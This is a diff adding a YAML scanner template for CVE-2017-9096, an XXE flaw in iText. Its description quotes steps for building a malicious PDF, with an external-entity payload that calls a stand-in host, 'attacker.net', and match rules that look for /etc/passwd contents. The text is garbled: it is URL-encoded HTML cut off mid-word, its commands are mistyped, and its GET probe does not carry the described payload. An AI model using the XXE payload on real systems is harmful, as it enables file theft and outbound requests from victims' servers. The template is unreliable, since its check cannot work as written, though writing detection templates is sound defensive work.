@@ -1,0 +1,125 @@
+Id:
+VulnIde: 'vuln-Tss-5398'
+Name: 'CVE-2017-9096-iText XML外部实体漏洞'
+CVEId: 'CVE-2017-9096'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/xdp/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      root:!:0:0
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-611'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2017-9096-iText XML外部实体漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2017-9096%3C/p%3E
+  %3Ch2%3E1。创建包含XXE的恶意PDF%3C/h2%3E
+  %3Cp%3E获取包含表格的PDF：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ewget https://www.pdfscripting.com/public/FreeStuff/PDFSamples/ModifySubmit_Example.pdf -O input.pdf
+  %3C/pre%3E
+  %3Cp%3E#解压PDF%3Cbr%3E
+  要做到这一点，您需要使用' qpdf--ject-streams =disable input.pdf outcome.pdf '来初始化PDF，然后您可以使用文本编辑器编辑PDF并添加恶意的文档。%3C/p%3E
+  %3Cp%3E#添加外部实体%3Cbr%3E
+  您可以将XEE放入第77行的XMP元数据中：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Estream
+  <?xpacket begin="ï»¿" id="W5M0MpCehiHzreSzNTczkc9d"?>
+  <!DOCTYPE foo [ <!ENTITY xxe2 SYSTEM "http://attacker.net" > ]>
+  <x:xmpmeta xmlns:x="adobe:ns:meta/" x:xmptk="Adobe XMP Core 4.0-c321 44.398116, Tue Aug 04 2009 14:24:39">
+  %3C/pre%3E
+  %3Cp%3E当然，也可以将参考文献放在某个地方，例如第88行：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<xap:CreatorTool>Adobe LiveCycle Designer 8.0 &xxe2;</xap:CreatorTool>
+  %3C/pre%3E
+  %3Cp%3E您还可以向文件添加公用XXE。%3Cbr%3E
+  请参阅原始文档中的这部分（从第740行开始）：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Estream
+  <?xml version="1.0" encoding="UTF-8"?>
+  <xdp:xdp xmlns:xdp="http://ns.adobe.com/xdp/">
+  endstream
+  endobj
+  %3C/pre%3E
+  %3Cp%3E更改为以下内容：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Estream
+  <?xml versio
+  
+  【判定依据】实体解析回显文件内容即判定。
+  【语料来源】xsssql（xsssql/aid-9129）
+Solution: |-
+  禁用外部实体解析（libxml SAFE_MODE 等），升级 XML 处理库版本。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109129
+  https://github.com/jakabakos/CVE-2017-9096
+  https://www.pdfscripting.com/public/FreeStuff/PDFSamples/ModifySubmit_Example.pdf
+  http://maven.apache.org/POM/4.0.0
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2017-9096-iText XML外部实体漏洞
+    Description: |
+      【语料描述】CVE-2017-9096-iText XML外部实体漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2017-9096%3C/p%3E
+      %3Ch2%3E1。创建包含XXE的恶意PDF%3C/h2%3E
+      %3Cp%3E获取包含表格的PDF：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ewget https://www.pdfscripting.com/public/FreeStuff/PDFSamples/ModifySubmit_Example.pdf -O input.pdf
+      %3C/pre%3E
+      %3Cp%3E#解压PDF%3Cbr%3E
+      要做到这一点，您需要使用' qpdf--ject-streams =disable input.pdf outcome.pdf '来初始化PDF，然后您可以使用文本编辑器编辑PDF并添加恶意的文档。%3C/p%3E
+      %3Cp%3E#添加外部实体%3Cbr%3E
+      您可以将XEE放入第77行的XMP元数据中：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Estream
+      <?xpacket begin="ï»¿" id="W5M0MpCehiHzreSzNTczkc9d"?>
+      <!DOCTYPE foo [ <!ENTITY xxe2 SYSTEM "http://attacker.net" > ]>
+      <x:xmpmeta xmlns:x="adobe:ns:meta/" x:xmptk="Adobe XMP Core 4.0-c321 44.398116, Tue Aug 04 2009 14:24:39">
+      %3C/pre%3E
+      %3Cp%3E当然，也可以将参考文献放在某个地方，例如第88行：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<xap:CreatorTool>Adobe LiveCycle Designer 8.0 &xxe2;</xap:CreatorTool>
+      %3C/pre%3E
+      %3Cp%3E您还可以向文件添加公用XXE。%3Cbr%3E
+      请参阅原始文档中的这部分（从第740行开始）：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Estream
+      <?xml version="1.0" encoding="UTF-8"?>
+      <xdp:xdp xmlns:xdp="http://ns.adobe.com/xdp/">
+      endstream
+      endobj
+      %3C/pre%3E
+      %3Cp%3E更改为以下内容：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Estream
+      <?xml versio
+      
+      【判定依据】实体解析回显文件内容即判定。
+      【语料来源】xsssql（xsssql/aid-9129）
+    Solution: |
+      禁用外部实体解析（libxml SAFE_MODE 等），升级 XML 处理库版本。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: XML External Entity Injection (xsssql aid-9129)
+    Description: |
+      [Corpus] XML External Entity Injection in the component described by the article (aid-9129). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable external entity resolution and upgrade XML processing libraries.
+    AffectedProducts: ""
